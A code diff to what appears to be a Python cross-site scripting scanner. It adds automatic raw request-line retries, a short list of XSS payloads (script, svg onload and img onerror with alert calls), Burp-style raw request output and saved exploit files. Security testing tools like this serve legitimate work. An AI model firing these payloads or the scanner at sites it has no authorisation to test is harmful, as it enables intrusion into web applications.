@@ -11,6 +11,7 @@ and fragment).
 import argparse
 import atexit
 import concurrent.futures
+import copy
 import json
 import os
 import re
@@ -212,6 +213,7 @@ class Options:
     scheme: str = "https"
     raw_request: str = ""
     raw_inject: bool = False
+    raw_auto: bool = True
     state: str = ""
     user_agent: str = ("Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 "
                        "(KHTML, like Gecko) Chrome/124.0 Safari/537.36")
@@ -434,7 +436,8 @@ def send(factory, limiter, point, value, opts, allow_redirects=None, count_block
     for attempt in range(attempts):
         limiter.wait()
         try:
-            if opts.raw_inject and point.location == "query":
+            if ((opts.raw_inject or point.meta.get("raw_inject"))
+                    and point.location == "query"):
                 r = xf_points.raw_request(kwargs, opts.user_agent, opts.timeout,
                                           opts.max_body)
             else:
@@ -833,7 +836,7 @@ def score_candidate(payload, ctx, reflection):
         base = 80 if (P.looks_executable(payload) and fits) else 25
     elif enc in ("mutated", "html-encoded-then-decoded"):
         base = 55 if (P.looks_executable(payload) and fits) else 15
-    elif enc in ("html-entity-escaped", "tag-stripped"):
+    elif enc in ("html-entity-escaped", "tag-stripped", "percent-encoded"):
         base = 10
     if ctx and ctx.get("context") == "script_string" and "alert(" in payload:
         base = max(base, 70 if fits else 45)
@@ -1012,6 +1015,81 @@ def _noquote_retry(point, value, token, opts, state, shot):
     return None, None
 
 
+def _raw_request_text(point, value, opts):
+    """Render the exact Burp-style request line sent by --raw-inject.
+
+    Browsers always percent-encode ``"``/``<``/``>``, so a finding that needs
+    those bytes to arrive literally is only reproducible from a raw HTTP
+    client. Emitting the request verbatim (and as a .req file) makes that
+    limitation explicit and replayable instead of hand-waving it.
+    """
+    try:
+        kwargs, _ = xf_points.build_request(point, value, opts)
+        parts = urlparse(kwargs.get("url") or point.url)
+        target = (parts.path or "/")
+        if parts.query:
+            target += "?" + parts.query
+        target = xf_points.raw_target_safe(target)
+        method = (kwargs.get("method") or "GET").upper()
+        hdrs = dict(kwargs.get("headers") or {})
+        ua = hdrs.pop("User-Agent", None) or opts.user_agent
+        lines = ["%s %s HTTP/1.1" % (method, target),
+                 "Host: %s" % (parts.netloc or urlparse(point.url).netloc),
+                 "User-Agent: %s" % ua]
+        for k, v in hdrs.items():
+            if k.lower() in ("host", "user-agent", "connection",
+                             "content-length"):
+                continue
+            lines.append("%s: %s" % (k, v))
+        lines.append("Connection: close")
+        return "\r\n".join(lines) + "\r\n\r\n"
+    except Exception:
+        return ""
+
+
+def _encoded_echo_entry(point, name, raw_payload, value, ctx, reflection,
+                        opts, state):
+    """Record one informational note when the canary is echoed encoded.
+
+    Some frameworks echo ``REQUEST_URI`` rather than the decoded parameter, so
+    a payload such as ``</textarea><svg onload=alert(token)>`` comes back as
+    ``%3c%2ftextarea%3e...``. The browser never parses that as markup: it is a
+    reflection, not an injection. Previously this was classified as "mutated"
+    and graded LIKELY (55), which produced false positives on URLs that only
+    echo their own query string.
+
+    One candidate per point keeps the report honest without 20 near-identical
+    lines. The detail points the analyst at ``--raw-inject`` because a server
+    that echoes the raw request line may still be injectable when the request
+    carries literal ``"``/``<`` bytes (browsers always percent-encode those).
+    """
+    key = (point.location, point.name)
+    seen = state.setdefault("encoded_echo", set())
+    if key in seen:
+        return None
+    seen.add(key)
+    hint = ("re-test the raw request line with --raw-inject"
+            if not getattr(opts, "raw_inject", False) else
+            "raw request line also percent-encoded by the server")
+    entry = {
+        "name": "encoded-echo",
+        "payload": raw_payload,
+        "value": value,
+        "context": (ctx or {}).get("context"),
+        "reflection": reflection,
+        "status": "ENCODED",
+        "confidence": 5,
+        "detail": "canary echoed percent-encoded (inert, not markup); " + hint,
+        "url": xf_points.build_request(point, value, opts)[1],
+        "body": "",
+        "curl": xf_points.curl_repro(point, value, opts),
+        "evidence": "",
+        "screenshot": "",
+        "hint": "raw-inject",
+    }
+    return entry, False
+
+
 def test_payload(ctx, point, name, raw_payload, opts, state):
     token = state["token"]
     value = P.canaryize(raw_payload, token)
@@ -1027,6 +1105,9 @@ def test_payload(ctx, point, name, raw_payload, opts, state):
     reflection = analyze_reflection(body, value, probe)
     if not reflection:
         return None
+    if reflection.get("encoding") == "percent-encoded":
+        return _encoded_echo_entry(point, name, raw_payload, value, ctx,
+                                   reflection, opts, state)
     score = score_candidate(value, ctx, reflection)
     if score < 40:
         return None
@@ -1048,6 +1129,9 @@ def test_payload(ctx, point, name, raw_payload, opts, state):
     if point.location in ("json", "graphql", "xml", "form", "multipart",
                           "multipart-filename", "header"):
         entry["body"] = _body_preview(point, value, opts)
+    if ((getattr(opts, "raw_inject", False) or point.meta.get("raw_inject"))
+            and point.location == "query"):
+        entry["raw_request"] = _raw_request_text(point, value, opts)
     # Only persist responses for plausible findings, with a global cap, so a
     # 1000-payload run does not fill the disk and freeze the desktop.
     if score >= 55 and state["ecount"][0] < getattr(opts, "evidence_max", 150):
@@ -1396,6 +1480,57 @@ def run_deep_bypass(ctx, point, opts, state, result, seed):
     return False
 
 
+_RAW_AUTO_PAYLOADS = (
+    '"><script>alert("__M__")</script>',
+    "'><script>alert('__M__')</script>",
+    '</title><script>alert("__M__")</script>',
+    '"><svg onload=alert("__M__")>',
+    '"><img src=x onerror=alert("__M__")>',
+)
+
+
+def _raw_auto_retry(point, opts, state, result, ctx, token):
+    """Replay a small raw-request-line sweep after an encoded echo is seen.
+
+    A server that echoes ``REQUEST_URI`` percent-encoded is usually echoing the
+    *raw* request line too; the payload never reaches a browser because browsers
+    encode ``"``/``<`` themselves. Re-sending the same parameter with literal
+    bytes (what Burp Repeater does) turns that dead echo into a real sink. This
+    ran automatically only after a per-point encoded echo, so normal scans keep
+    their existing wire format.
+    """
+    if not ctx or state["stop"].is_set():
+        return False
+    raw_point = copy.copy(point)
+    raw_point.meta = dict(point.meta, raw_inject=True)
+    emit(c("    -> request URI echoed encoded; retrying raw request line "
+           "(Burp-style)", "magenta"))
+    for i, payload in enumerate(_RAW_AUTO_PAYLOADS):
+        if state["stop"].is_set():
+            break
+        try:
+            out = test_payload(ctx, raw_point, "rawauto:%d" % i, payload,
+                               opts, state)
+        except Exception as e:
+            result["notes"].append("raw auto error: %s" % str(e)[:120])
+            continue
+        if not out:
+            continue
+        entry, confirmed = out
+        result["candidates"].append(entry)
+        if confirmed:
+            result["confirmed"] = True
+            emit(c("    [CONFIRMED] rawauto:%d -> %s" %
+                   (i, entry["detail"][:120]), "green"))
+            return True
+        emit(c("    [!] %s (%s) rawauto:%d" %
+               (entry["status"], entry["confidence"], i), "yellow"))
+    result["notes"].append(
+        "request URI echoed percent-encoded; raw request-line retry found no "
+        "execution (a browser cannot send these bytes anyway)")
+    return False
+
+
 def scan_point(point, opts, shared_state):
     token = "zq" + secrets.token_hex(5)
     state = dict(shared_state)
@@ -1547,6 +1682,12 @@ def scan_point(point, opts, shared_state):
             # hit. Seeds are only a fallback when no payload proves execution.
         if cand_cap and len(cands) >= cand_cap:
             break
+    if (not stop and state.get("encoded_echo") and point.location == "query"
+            and not getattr(opts, "raw_inject", False)
+            and getattr(opts, "raw_auto", True)
+            and not state["stop"].is_set()):
+        if _raw_auto_retry(point, opts, state, result, ctx, token):
+            stop = True
     if not stop and getattr(opts, "ai_fallback", False) and context_is_executable(ctx):
         blocked = "".join(sorted(xf_filter.blocked_chars(prof) if prof else set()))
         ai_payloads = xf_ai.generate(ctx, blocked, getattr(opts, "ai_model", ""),
@@ -1624,6 +1765,11 @@ def scan_point(point, opts, shared_state):
         stop = _test_encoded(ctx, point, opts, state, result)
     if not stop and (getattr(opts, "hpp", False) or getattr(opts, "structural", False)):
         stop = _test_structural(ctx, point, opts, state, result)
+    if result["confirmed"]:
+        # An encoded echo on the same point is superseded once execution is
+        # proven; keep the report free of a contradictory informational row.
+        cands[:] = [c for c in cands
+                    if (c.get("status") or "").upper() != "ENCODED"]
     result["candidates"] = cands
     blocked_delta = state["blocked"][0]
     if blocked_delta:
@@ -2377,6 +2523,9 @@ def build_argparser():
     ap.add_argument("--raw-inject", action="store_true",
                     help="send query values as literal bytes (no URL encoding); "
                          "finds reflection that only occurs with raw quotes/angles")
+    ap.add_argument("--no-raw-auto", dest="raw_auto", action="store_false",
+                    help="do not automatically retry a percent-encoded request-URI "
+                         "echo with literal request-line bytes")
     ap.add_argument("--scheme", default="https", choices=["http", "https"])
     ap.add_argument("--inject-header", action="append", default=[])
     ap.add_argument("--inject-cookie", action="append", default=[])
@@ -2666,8 +2815,16 @@ def emit_exploit(results, opts, outdir, stamp):
             lines.append("  url     : %s" % cand["url"])
         if cand.get("curl"):
             lines.append("  curl    : %s" % cand["curl"])
+        if cand.get("raw_request"):
+            lines.append("  burp    : raw request below (literal bytes; browsers")
+            lines.append("            percent-encode these, so a browser URL")
+            lines.append("            will NOT reproduce this variant)")
         if cand.get("screenshot"):
             lines.append("  screen  : %s" % cand["screenshot"])
+        if cand.get("raw_request"):
+            lines.append("")
+            lines.append("[RAW REQUEST]")
+            lines.append(cand["raw_request"].rstrip("\r\n"))
     if dom:
         lines.append("  DOM sink: %s <- %s (%s)" %
                      (dom.get("sink"), dom.get("source"), dom.get("script")))
@@ -2681,6 +2838,12 @@ def emit_exploit(results, opts, outdir, stamp):
         with open(path, "w", encoding="utf-8") as f:
             f.write(text + "\n")
         emit("exploit saved: %s" % path)
+        req = (best[1].get("raw_request") if best else "") or ""
+        if req:
+            req_path = path[:-4] + ".req" if path.endswith(".txt") else path + ".req"
+            with open(req_path, "w", encoding="utf-8", newline="") as f:
+                f.write(req)
+            emit("raw request saved: %s" % req_path)
     except Exception as e:
         emit(c("exploit save failed: %s" % e, "yellow"))
     return best[1].get("payload") if best else None
@@ -3028,6 +3191,7 @@ def main():
         mass_baseline=a.mass_baseline, mass_dry_run=a.mass_dry_run,
         mass_limit=a.mass_limit,
         user_agent=a.user_agent, params=a.param, raw_inject=a.raw_inject,
+        raw_auto=a.raw_auto,
         filter_infer=a.filter_infer, filterinfer_profile={},
         filter_budget=a.filter_budget, filter_profile_out=a.filter_profile_out,
     )
